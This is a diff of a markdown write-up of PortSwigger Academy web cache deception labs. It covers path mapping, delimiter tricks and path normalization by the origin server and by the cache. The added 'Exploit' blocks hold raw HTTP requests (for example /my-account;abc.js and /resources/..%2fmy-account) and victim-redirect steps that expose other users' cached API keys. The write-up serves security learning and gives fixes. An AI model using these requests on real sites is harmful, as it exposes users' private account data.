@@ -6,9 +6,7 @@
 
 ## Concept
 
-Web cache deception is a vulnerability that causes a cache to store sensitive, user-specific responses and serve them to other users. It happens when the application returns a personalized page (e.g. a user's account page containing an API key) for a request whose URL looks like a static resource (e.g. `/my-account/abc.js`). The cache, keyed on the URL path, treats the response as cacheable because of its file extension or path, and stores it. A subsequent request to the same URL from an attacker retrieves the cached, victim-specific content.
-
-The root cause is usually a mismatch between how the application handles the path (treating the suffix as ignorable and serving the account page) and how the cache classifies the response (treating it as a static, cacheable asset). Prevention involves configuring the cache to not store responses with `Set-Cookie` or sensitive content, disabling caching for dynamic endpoints, and ensuring the application returns `404` for malformed paths rather than serving content.
+Web Cache Deception causes a cache to store user-specific responses (account pages, API keys) by making the URL look like a static resource (`.js`, `.css`, `.svg`). The cache keys on URL path/extension, stores the personalized response. Attacker retrieves cached victim data. Root cause: mismatch between app path handling (ignores suffix, serves dynamic page) and cache classification (treats as static, cacheable). Fix: don't cache responses with `Set-Cookie`/sensitive content, disable caching for dynamic endpoints, return `404` for malformed paths.
 
 ---
 
@@ -18,13 +16,25 @@ The root cause is usually a mismatch between how the application handles the pat
 **Screenshots:**
 
 ![Baseline my-account wiener API key](images/01-path-mapping-exploitation/01-baseline-my-account-wiener-api-key.png)
-![Path mapping request my-account abc js](images/01-path-mapping-exploitation/02-path-mapping-request-my-account-abc-js.png)
+![Path mapping request my-account abc.js](images/01-path-mapping-exploitation/02-path-mapping-request-my-account-abc-js.png)
 ![Path mapping response cacheable](images/01-path-mapping-exploitation/03-path-mapping-response-cacheable.png)
-![Exploit server redirect my-account abc js](images/01-path-mapping-exploitation/04-exploit-server-redirect-my-account-abc-js.png)
+![Exploit server redirect my-account abc.js](images/01-path-mapping-exploitation/04-exploit-server-redirect-my-account-abc-js.png)
 ![Access log victim visit](images/01-path-mapping-exploitation/05-access-log-victim-visit.png)
 ![Leaked carlos my-account unauthenticated](images/01-path-mapping-exploitation/06-leaked-carlos-my-account-unauthenticated.png)
 
-Requesting `/my-account/abc.js` returns the user's account page (`200 OK`) containing wiener's API key, with `cache-control: max-age=30` and `x-cache: miss`. The response is cacheable because of the `.js` extension. An exploit server redirects the victim to `/my-account/abc.js`, populating the cache with the victim's account data. The attacker then retrieves the cached response and reads carlos's API key (`k394AIQbAwGJ200T2SFLQO1yYpSaTui7`).
+App serves `/my-account` (dynamic) at `/my-account/abc.js` (looks static). Response: `200 OK`, contains API key, headers `cache-control: max-age=30`, `x-cache: miss`.
+
+**Exploit:**
+
+```
+1. Attacker visits /my-account/abc.js → cache miss, stores wiener's account
+2. Exploit server redirects victim to /my-account/abc.js → cache populated with victim's account
+3. Attacker requests /my-account/abc.js → x-cache: hit, gets victim's API key
+```
+
+Victim API key leaked: `k394AIQbAwGJ200T2SFLQO1yYpSaTui7`.
+
+Root cause: App ignores `/abc.js` suffix, serves account page; cache sees `.js` extension, caches response.
 
 </details>
 
@@ -39,13 +49,24 @@ Requesting `/my-account/abc.js` returns the user's account page (`200 OK`) conta
 ![Subpath test request my-account abc 404](images/02-path-delimiter-exploitation/02-subpath-test-request-my-account-abc-404.png)
 ![Subpath test response my-account abc not found](images/02-path-delimiter-exploitation/03-subpath-test-response-my-account-abc-not-found.png)
 ![Python output delimiters 200](images/02-path-delimiter-exploitation/04-python-output-delimiters-200.png)
-![Delimiter test request my-account semicolon abc js](images/02-path-delimiter-exploitation/05-delimiter-test-request-my-account-semicolon-abc-js.png)
-![Delimiter test response cacheable semicolon abc js](images/02-path-delimiter-exploitation/06-delimiter-test-response-cacheable-semicolon-abc-js.png)
-![Exploit server redirect my-account semicolon abc js](images/02-path-delimiter-exploitation/07-exploit-server-redirect-my-account-semicolon-abc-js.png)
+![Delimiter test request my-account semicolon abc.js](images/02-path-delimiter-exploitation/05-delimiter-test-request-my-account-semicolon-abc-js.png)
+![Delimiter test response cacheable semicolon abc.js](images/02-path-delimiter-exploitation/06-delimiter-test-response-cacheable-semicolon-abc-js.png)
+![Exploit server redirect my-account semicolon abc.js](images/02-path-delimiter-exploitation/07-exploit-server-redirect-my-account-semicolon-abc-js.png)
 ![Access log victim visit](images/02-path-delimiter-exploitation/08-access-log-victim-visit.png)
 ![Leaked carlos my-account unauthenticated](images/02-path-delimiter-exploitation/09-leaked-carlos-my-account-unauthenticated.png)
 
-The application treats `/my-account;abc.js` as the account page (`200 OK`), while a subpath test of `/my-account/abc` returns `404 Not Found`. A delimiter-test script confirms `;` produces `200`. The response for `/my-account;abc.js` includes `cache-control: max-age=30` and `x-cache: miss`, making it cacheable. An exploit server redirects the victim to `/my-account;abc.js`, and the attacker retrieves carlos's API key (`CMUJSMDdtFoRzyo0rl9QuStvpLvBy5hJ`) from the cached response.
+App treats `;` as path delimiter: `/my-account;abc.js` → serves account page (`200 OK`, cacheable). Subpath `/my-account/abc` returns `404`. Delimiter test script confirms `;` produces `200`.
+
+**Exploit:**
+
+```
+GET /my-account;abc.js HTTP/2
+Host: <target>.web-security-academy.net
+```
+
+Response: `cache-control: max-age=30`, `x-cache: miss`. Exploit server redirects victim to `/my-account;abc.js`. Attacker retrieves cached victim API key: `CMUJSMDdtFoRzyo0rl9QuStvpLvBy5hJ`.
+
+Root cause: App normalizes `;` as delimiter, serves dynamic page; cache doesn't normalize, treats full path as static.
 
 </details>
 
@@ -59,12 +80,12 @@ The application treats `/my-account;abc.js` as the account page (`200 OK`), whil
 ![Login wiener form](images/03-origin-server-normalization/01-login-wiener-form.png)
 ![Baseline my-account wiener API key](images/03-origin-server-normalization/02-baseline-my-account-wiener-api-key.png)
 ![Home page and mitmproxy flows overview](images/03-origin-server-normalization/03-home-page-and-mitmproxy-flows-overview.png)
-![Static request resources images blog svg](images/03-origin-server-normalization/04-static-request-resources-images-blog-svg.png)
-![Static response blog svg cacheable](images/03-origin-server-normalization/05-static-response-blog-svg-cacheable.png)
-![Prefix test request imoon07 resources blog svg 404](images/03-origin-server-normalization/06-prefix-test-request-imoon07-resources-blog-svg-404.png)
+![Static request resources images blog.svg](images/03-origin-server-normalization/04-static-request-resources-images-blog-svg.png)
+![Static response blog.svg cacheable](images/03-origin-server-normalization/05-static-response-blog-svg-cacheable.png)
+![Prefix test request imoon07 resources blog.svg 404](images/03-origin-server-normalization/06-prefix-test-request-imoon07-resources-blog-svg-404.png)
 ![Prefix test response 404 not found](images/03-origin-server-normalization/07-prefix-test-response-404-not-found.png)
-![Normalization test request imoon07 dotdot encoded resources blog svg](images/03-origin-server-normalization/08-normalization-test-request-imoon07-dotdot-encoded-resources-blog-svg.png)
-![Normalization test response blog svg 200](images/03-origin-server-normalization/09-normalization-test-response-blog-svg-200.png)
+![Normalization test request imoon07 dotdot encoded resources blog.svg](images/03-origin-server-normalization/08-normalization-test-request-imoon07-dotdot-encoded-resources-blog-svg.png)
+![Normalization test response blog.svg 200](images/03-origin-server-normalization/09-normalization-test-response-blog-svg-200.png)
 ![Inverted payload request resources dotdot slash encoded my-account](images/03-origin-server-normalization/10-inverted-payload-request-resources-dotdot-slash-encoded-my-account.png)
 ![Inverted payload response cacheable](images/03-origin-server-normalization/11-inverted-payload-response-cacheable.png)
 ![Mitmproxy edit request menu](images/03-origin-server-normalization/12-mitmproxy-edit-request-menu.png)
@@ -79,7 +100,28 @@ The application treats `/my-account;abc.js` as the account page (`200 OK`), whil
 ![Retrieve response body carlos API key](images/03-origin-server-normalization/21-retrieve-response-body-carlos-api-key.png)
 ![Leaked carlos my-account browser](images/03-origin-server-normalization/22-leaked-carlos-my-account-browser.png)
 
-The origin server normalizes path traversal sequences, so `/resources/..%2fmy-account` resolves to `/my-account` and returns the account page (`200 OK`) with wiener's API key. A direct prefix test (`/imoon07/resources/images/blog.svg`) returns `404`, but the dotdot-encoded variant returns `200`. The response is cacheable (`cache-control: max-age=30`, `x-cache: miss`). After removing the session cookie, an unauthenticated request to `/resources/..%2fmy-account` returns `302` to `/login`, which is also cached. An exploit server redirects the victim, and the attacker retrieves carlos's API key (`ATLSZWBSIIVAz4Sr3jCeYbGZCESqwuni`) from the cached response.
+Origin server normalizes path traversal: `/resources/..%2fmy-account` → resolves to `/my-account` (`200 OK`, API key). Prefix test `/imoon07/resources/images/blog.svg` returns `404`, but dotdot-encoded `/resources/..%2fmy-account` returns `200`. Response cacheable.
+
+**Exploit:**
+
+```
+# Normalized path
+GET /resources/..%2fmy-account HTTP/2
+Host: <target>.web-security-academy.net
+# 200 OK, API key, cacheable
+
+# Unauthenticated → 302 to /login, also cached
+GET /resources/..%2fmy-account HTTP/2
+Host: <target>.web-security-academy.net
+# 302 Found, Location: /login, cacheable
+
+# Exploit server redirects victim
+# Attacker retrieves cached response
+GET /resources/..%2fmy-account HTTP/2
+# x-cache: hit, carlos API key: ATLSZWBSIIVAz4Sr3jCeYbGZCESqwuni
+```
+
+Root cause: Origin server normalizes `..%2f` to `/`, serves account page; cache keys on raw URL, caches dynamic response.
 
 </details>
 
@@ -94,9 +136,62 @@ The origin server normalizes path traversal sequences, so `/resources/..%2fmy-ac
 ![Baseline wiener API key](images/04-cache-server-normalization/02-baseline-wiener-api-key.png)
 ![Flow resources header css 200](images/04-cache-server-normalization/03-flow-resources-header-css-200.png)
 ![Flow response cacheable miss](images/04-cache-server-normalization/04-flow-response-cacheable-miss.png)
+![Delimiter hash request my-account#resources](images/04-cache-server-normalization/05-delimiter-hash-request-my-account-hash-resources.png)
+![Delimiter hash response cacheable miss](images/04-cache-server-normalization/06-delimiter-hash-response-cacheable-miss.png)
+![Delimiter question mark request my-account?resources](images/04-cache-server-normalization/07-delimiter-question-mark-request-my-account-question-resources.png)
+![Delimiter question mark response](images/04-cache-server-normalization/08-delimiter-question-mark-response.png)
+![Delimiter hash encoded request my-account%23resources](images/04-cache-server-normalization/09-delimiter-hash-encoded-request-my-account-23-resources.png)
+![Delimiter question mark encoded request my-account%3fresources](images/04-cache-server-normalization/10-delimiter-question-mark-encoded-request-my-account-3f-resources.png)
+![Delimiter question mark encoded response](images/04-cache-server-normalization/11-delimiter-question-mark-encoded-response.png)
+![Repeater my-account#resources set-cookie](images/04-cache-server-normalization/12-repeater-my-account-23-resources-set-cookie.png)
+![Terminal decode # resources](images/04-cache-server-normalization/13-terminal-decode-23-resources.png)
+![Delimiter hash encoded response 302 login](images/04-cache-server-normalization/14-delimiter-hash-encoded-response-302-login.png)
+![Delimiter hash encoded response 302 headers](images/04-cache-server-normalization/15-delimiter-hash-encoded-response-302-headers.png)
 ![Exploit server body script redirect](images/04-cache-server-normalization/16-exploit-server-body-script-redirect.png)
+![Baseline wiener API key 2](images/04-cache-server-normalization/17-baseline-wiener-api-key-2.png)
+![Terminal unquote command](images/04-cache-server-normalization/18-terminal-unquote-command.png)
+![Exploit delivery request my-account%23resources 200](images/04-cache-server-normalization/19-exploit-delivery-request-my-account-23-resources-200.png)
+![Exploit delivery response cacheable miss](images/04-cache-server-normalization/20-exploit-delivery-response-cacheable-miss.png)
+![Exploit delivery response body](images/04-cache-server-normalization/21-exploit-delivery-response-body.png)
+![Exploit delivery flow overview](images/04-cache-server-normalization/22-exploit-delivery-flow-overview.png)
+![Blank exploit server view](images/04-cache-server-normalization/23-blank-exploit-server-view.png)
+![Unauthenticated request 302 login](images/04-cache-server-normalization/24-unauthenticated-request-302-login.png)
+![Unauthenticated response 302 headers](images/04-cache-server-normalization/25-unauthenticated-response-302-headers.png)
 ![Retrieved carlos API key leaked](images/04-cache-server-normalization/26-retrieved-carlos-api-key-leaked.png)
+![Access log victim and attacker](images/04-cache-server-normalization/27-access-log-victim-and-attacker.png)
+![Terminal identify path delimiters output](images/04-cache-server-normalization/28-terminal-identify-path-delimiters-output.png)
 
-The cache server normalizes path delimiters, so a request to `/my-account%23/resources` or `/my-account%3f/resources` is treated as the account page (`200 OK`) containing wiener's API key. The response is cacheable (`cache-control: max-age=30`, `x-cache: miss`). An exploit server delivers a script that redirects the victim to the normalized URL, populating the cache with the victim's data. The attacker retrieves carlos's API key (`AtSWz2bntQokENABpbP7s2hCyKzoX0rD`) from the cached response.
+Cache server normalizes delimiters (`#`, `?`) in path. `/my-account%23/resources` (URL-encoded `#`) → cache normalizes to `/my-account/resources`, serves account page (`200 OK`, cacheable). Unauthenticated → `302` to `/login`, also cached.
+
+**Exploit:**
+
+```
+# Cache normalizes %23 (#) → serves /my-account
+GET /my-account%23/resources HTTP/2
+Host: <target>.web-security-academy.net
+# 200 OK, API key, cacheable
+
+# Unauthenticated
+GET /my-account%23/resources HTTP/2
+# 302 Found, Location: /login, cacheable
+
+# Exploit server redirects victim
+# Attacker retrieves
+GET /my-account%23/resources HTTP/2
+# x-cache: hit, carlos API key: AtSWz2bntQokENABpbP7s2hCyKzoX0rD
+```
+
+Root cause: Cache server decodes/normalizes delimiters (`%23`→`#`, `%3f`→`?`) before keying, treats as static resource; app serves dynamic page.
+
+</details>
+
+---
+
+<details>
+<summary>5. Exploiting exact-match cache rules for web cache deception</summary>
+
+**Screenshots:**
+
+*No screenshots available yet for this section, maybe next time*
 
 </details>
